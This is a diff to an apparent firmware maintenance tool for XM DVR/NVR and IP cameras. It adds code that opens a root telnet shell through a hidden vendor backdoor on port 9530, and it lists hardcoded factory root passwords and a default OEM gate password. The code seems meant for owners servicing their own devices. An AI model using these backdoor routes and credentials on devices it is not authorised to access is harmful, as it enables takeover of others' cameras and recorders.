@@ -11,6 +11,8 @@ import time
 import requests
 import zipfile
 
+import xmtelnet
+
 TELNET_PORT = 4321
 ARCHIVE_URL = "https://github.com/widgetii/xmupdates/raw/main/archive"
 
@@ -19,6 +21,11 @@ ARCHIVE_URL = "https://github.com/widgetii/xmupdates/raw/main/archive"
 # (`telnetctrl 1`); 50119 was observed on GK7205V300 + 000699H7.
 DEFAULT_TELNET_PORTS = (23, 4321, 50119)
 
+# Hidden dvrHelper gate (XM DVR/NVR firmware): a listener on this port
+# spawns `telnetd xmforever` (= port 23, root) for callers that pass its
+# XM3DES challenge-response. See xmtelnet.py.
+XM_TELNETD_PORT = 9530
+
 # Root passwords of the stock telnet, tried in order. The password changed
 # between firmware builds: xmhdipc is the classic one; builds from 2021 on
 # (seen on HI3516EV300_85H50AI 000529B2 build 2021-03-03 and on a 2024
@@ -26,6 +33,11 @@ DEFAULT_TELNET_PORTS = (23, 4321, 50119)
 TELNET_CREDENTIALS = (
     ("root", "xmhdipc"),
     ("root", "Hp#!8CocD_g"),
+    # For the `telnetd xmforever` session opened through the 9530
+    # dvrHelper gate: busybox login checks the DES-crypt field of
+    # /etc/xmtelnetdpw, absxcfbgXtb3o == crypt("xc3511", "ab").
+    # Observed on an NBD6804T-F NVR (HI3520DV200).
+    ("root", "xc3511"),
 )
 
 # InstallDesc that bypasses Hardware/Vendor/Flash validation ("SkipCheck"
@@ -115,6 +127,34 @@ def check_port(host_ip, port):
     a_socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     result_of_check = a_socket.connect_ex((host_ip, port))
     return result_of_check == 0
+
+
+def enable_telnet_via_9530(host_ip, passwd=xmtelnet.XM9530_PASSWD,
+                            ports=DEFAULT_TELNET_PORTS, wait_timeout=120):
+    """No-reboot enable path for XM DVRs/NVRs: probe for the dvrHelper
+    gate on port 9530 (its presence is the device-property check -- it
+    only exists on XM firmware with the dvrHelper telnet backdoor), and
+    if present run the XM3DES handshake from xmtelnet.py. Unlike the
+    InstallDesc route this needs neither DVRIP credentials nor a
+    reboot, and it works on NVR firmware where the SkipCheck exploit
+    is unavailable. Returns the telnet port, or None."""
+    if not check_port(host_ip, XM_TELNETD_PORT):
+        return None
+    if not xmtelnet.open_telnet_9530(host_ip, passwd=passwd):
+        # EITHER refused (recoverable, printed by xmtelnet) OR the one
+        # bad-digest rule fired (9530 dead until reboot, also printed).
+        # Do not retry from here, whatever the reason.
+        return None
+    telnet_port = next(
+        (p for p in ports if p != XM_TELNETD_PORT and check_port(host_ip, p)),
+        None)
+    if telnet_port:
+        print(f"Telnet open on {host_ip}:{telnet_port} "
+              "(no reboot needed -- dvrHelper route)")
+        return telnet_port
+    print("9530 said Open:OK but no telnet port answered; "
+          "check for a port-forward/NAT issue.")
+    return None
 
 
 def extract_gen(swver):
@@ -231,8 +271,13 @@ def telnet_login(host_ip, port, credentials=TELNET_CREDENTIALS):
 
 def do_backup_via_telnet(host_ip, nfs_share, mount_point="/utils",
                          user="admin", password="",
-                         telnet_ports=DEFAULT_TELNET_PORTS):
+                         telnet_ports=DEFAULT_TELNET_PORTS,
+                         xm_passwd=xmtelnet.XM9530_PASSWD):
     telnet_port = next((p for p in telnet_ports if check_port(host_ip, p)), None)
+    if telnet_port is None:
+        # First: the no-reboot dvrHelper route (XM DVRs/NVRs, port 9530).
+        telnet_port = enable_telnet_via_9530(host_ip, passwd=xm_passwd,
+                                             ports=telnet_ports)
     if telnet_port is None:
         print(f"Telnet closed on {host_ip}, enabling via SkipCheck InstallDesc...")
         telnet_port = enable_telnet_via_dvrip(host_ip, user, password, telnet_ports)
@@ -312,6 +357,7 @@ def open_telnet(host_ip, port, **kwargs):
     user = kwargs.get("username", "admin")
     password = kwargs.get("password", "")
     ports = kwargs.get("ports") or DEFAULT_TELNET_PORTS
+    xm_passwd = kwargs.get("xm_passwd", xmtelnet.XM9530_PASSWD)
 
     if make_backup:
         if not nfs_share:
@@ -320,9 +366,17 @@ def open_telnet(host_ip, port, **kwargs):
             return False
         return do_backup_via_telnet(host_ip, nfs_share,
                                     user=user, password=password,
-                                    telnet_ports=ports)
+                                    telnet_ports=ports,
+                                    xm_passwd=xm_passwd)
 
     if not make_telnet:
+        # Prefer the no-reboot dvrHelper route when the device has the
+        # 9530 backdoor (XM DVRs/NVRs); fall back to InstallDesc +
+        # reboot otherwise (or when the gate refuses us).
+        opened = enable_telnet_via_9530(host_ip, passwd=xm_passwd, ports=ports)
+        if opened:
+            print(f"Now use 'telnet {host_ip} {opened}' to login")
+            return True
         return enable_telnet_via_dvrip(host_ip, user=user, password=password,
                                        ports=ports) is not None
 
@@ -401,6 +455,14 @@ def main():
         help="Comma-separated telnet ports to probe after reboot "
              "(post-reboot port is firmware-determined). "
              f"Default {','.join(str(p) for p in DEFAULT_TELNET_PORTS)}.",
+    )
+    parser.add_argument(
+        "--xm-passwd",
+        default=xmtelnet.XM9530_PASSWD.decode(),
+        help="OEM password for the dvrHelper 9530 gate (first 8 bytes of "
+             "/mnt/custom/TelnetOEMPasswd on the device; default is XM's "
+             "built-in '2wj9fsa2'). CAUTION: one wrong answer disables the "
+             "9530 listener until the device reboots.",
     )
     args = parser.parse_args()
     kwargs = vars(args)
